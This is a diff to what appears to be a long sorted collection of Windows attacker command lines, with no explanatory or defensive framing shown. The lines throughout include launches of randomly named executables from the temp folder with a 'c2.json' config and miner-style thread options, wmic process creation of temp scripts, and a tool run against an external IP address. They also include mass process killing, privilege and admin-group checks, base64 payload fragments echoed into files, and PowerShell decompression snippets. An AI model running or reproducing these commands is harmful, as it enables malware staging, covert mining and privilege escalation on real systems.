 taskkill /f /im wefd7e.exe >nul 2>&1
 taskkill /f /im wf0e9f.exe >nul 2>&1
+taskkill /f /im wf1559.exe >nul 2>&1
 taskkill /f /im wf30ff.exe >nul 2>&1
 taskkill /f /im wf8495.exe >nul 2>&1
 taskkill /f /im wf9247.exe >nul 2>&1
@@ -8268,6 +8279,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w0cc4c.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w0ccb4.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w0dbcd.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w0e6c6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w11b87.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w12bdb.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w130bb.cmd"
@@ -8275,6 +8287,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w13dfd.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w157ed.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w16260.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w16b09.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w16b51.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1c51e.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w1e2cb.cmd"
@@ -8393,6 +8406,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w828ae.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w82d5a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w82f51.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w841e1.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w867ad.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w8849a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w887a5.cmd"
@@ -8976,6 +8990,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w0c25d.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w0cc4c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w0ccb4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w0dbcd.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w0e6c6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w0edba.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w0f511.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w11b87.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -8988,6 +9003,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w14a91.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w14f9b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w157ed.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w16260.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w16b09.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w16b51.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w16f38.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w172a1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9018,6 +9034,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w23de8.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w24445.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w246ae.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w24787.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w255fc.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2625d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w26502.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w26632.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9173,6 +9190,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w7f31e.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w828ae.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w82d5a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w82f51.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w841e1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w84bff.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w85dbf.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w867ad.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9289,6 +9307,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\wd37d6.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd3d18.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd406b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd5289.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wd589d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd5a33.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd613e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd73b0.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -11318,6 +11337,7 @@ echo qtest
 echo rAAAAADHRcD/////8g8QFMLyDxBFiIt9zMdF/AEAAABIjUYBZg8QyIPHAfIPXsqJfcjyDyzRZg/vyfIPKsryD1nKjUowiA7yD1zBZg/vyWYPLsF6Bg+ETAMAAPIPECVgUAAAZg/v2+tGZi4PH4QAAAAAAPIPWcSDwQFIg8ABiU38Zg8QyPIPXsryDyzRZg/vyfIPKsryD1nKjUowiEj/8g9cwWYPLsN6Bg+E+AIAAItN/Dt
 echo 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 …
 echo sAUmlQEAAACGACYPdEawBU+VAQAAAIYA6BB1DrAFT5UBAAAAhgDkEnUOsAUmlQEAAACGADAUdEawBVeVAQAAAIYAQhWJRrAFYJUBAAAAhgCVFolGsAUulQEAAACGAFUAe0awBSaVAQAAAIYA5wV0RrAFaZUBAAAAhgDoCaYesAVxlQEAAACGAEcNjkawBXqVAQAAAIYANw+VRrAFg5UBAAAAhgASEZVGsAWNlQEAAACGAPU
+echo sPBztzB > C:\Users\Public\m884f69b.txt
 echo siq+Ks0q1SrdKu4q/SoIKxgrHSskKy0rTitYK2EraCuJK6wr0yvfK+Yr/ysSLBosMCw2LEUsTSxGLQMAAQAIAAIACwAFAAwADgANABQADwAWABMAGAAUABsAHwAdACAAIQAhACIAIgAjACMAJAAkACoAJQAxACYANgAnAD4AKABAACkAQgAqAE0AKwBOACwAUwAtAFYALgBYAC8AYwAwAGUAMQBnADIAagAzAHYANAB4ADU
 echo try { $ds=[System.IO.Compression.DeflateStream]::new($ms,[System.IO.Compression.CompressionMode]::Decompress); $o=New-Object System.IO.MemoryStream; $ds.CopyTo($o); W ("P3 deflate="+$o.Length) } catch { W ("P3 ERR "+$_.Exception.Message) }
 echo try { $gz.CopyTo($o); [IO.File]::AppendAllText($log,"G2 copy len="+$o.Length+"`r`n") } catch { [IO.File]::AppendAllText($log,"G2 ERR "+$_.Exception.Message+"`r`n") }
@@ -12433,6 +12453,7 @@ taskkill /F /PID 10084 >nul 2>&1
 taskkill /F /PID 10124 >nul 2>&1
 taskkill /F /PID 10140 >nul 2>&1
 taskkill /F /PID 10212 >nul 2>&1
+taskkill /F /PID 10276 >nul 2>&1
 taskkill /F /PID 10300 /PID 5768 >nul 2>&1
 taskkill /F /PID 10316 >nul 2>&1
 taskkill /F /PID 10320 >nul 2>&1
@@ -12451,7 +12472,6 @@ taskkill /F /PID 10640 >nul 2>&1
 taskkill /F /PID 10648 >nul 2>&1
 taskkill /F /PID 10700 /PID 10944 >nul 2>&1
 taskkill /F /PID 10720 >nul 2>&1
-taskkill /F /PID 10724 >nul 2>&1
 taskkill /F /PID 10836 >nul 2>&1
 taskkill /F /PID 10848 >nul 2>&1
 taskkill /F /PID 10888 /PID 11536 >nul 2>&1
@@ -12516,6 +12536,7 @@ taskkill /F /PID 12204 >nul 2>&1
 taskkill /F /PID 12216 >nul 2>&1
 taskkill /F /PID 12236 >nul 2>&1
 taskkill /F /PID 12256 >nul 2>&1
+taskkill /F /PID 12288 >nul 2>&1
 taskkill /F /PID 12360 >nul 2>&1
 taskkill /F /PID 12364 /PID 6548 >nul 2>&1
 taskkill /F /PID 12388 >nul 2>&1
@@ -12550,6 +12571,7 @@ taskkill /F /PID 5244 /PID 11848 >nul 2>&1
 taskkill /F /PID 5268 >nul 2>&1
 taskkill /F /PID 5312 >nul 2>&1
 taskkill /F /PID 5324 >nul 2>&1
+taskkill /F /PID 5348 >nul 2>&1
 taskkill /F /PID 5352 & echo ---- & echo END 2>&1
 taskkill /F /PID 5392 >nul 2>&1
 taskkill /F /PID 5428 >nul 2>&1
@@ -12629,6 +12651,7 @@ taskkill /F /PID 7316 >nul 2>&1
 taskkill /F /PID 7320 >nul 2>&1
 taskkill /F /PID 7384 /PID 11600 >nul 2>&1
 taskkill /F /PID 7384 >nul 2>&1
+taskkill /F /PID 7488 /PID 9700 >nul 2>&1
 taskkill /F /PID 7508 >nul 2>&1
 taskkill /F /PID 7536 >nul 2>&1
 taskkill /F /PID 7560 /PID 9648 >nul 2>&1
@@ -13176,7 +13199,6 @@ where curl
 where curl&where certutil&where powershell>C:\Windows\Temp\w2.txt
 where curl&where certutil&where powershell>C:\Windows\Temp\w3.txt
 where winrs > C:\\Users\\Public\\cw.txt 2>&1
-whoami & hostname & ver
 whoami /groups | findstr /i "admin S-1-5-32-544"
 whoami /priv | findstr /i Impersonate
 whoami > C:\Windows\Temp\o_j0fqi5.txt 2>&1
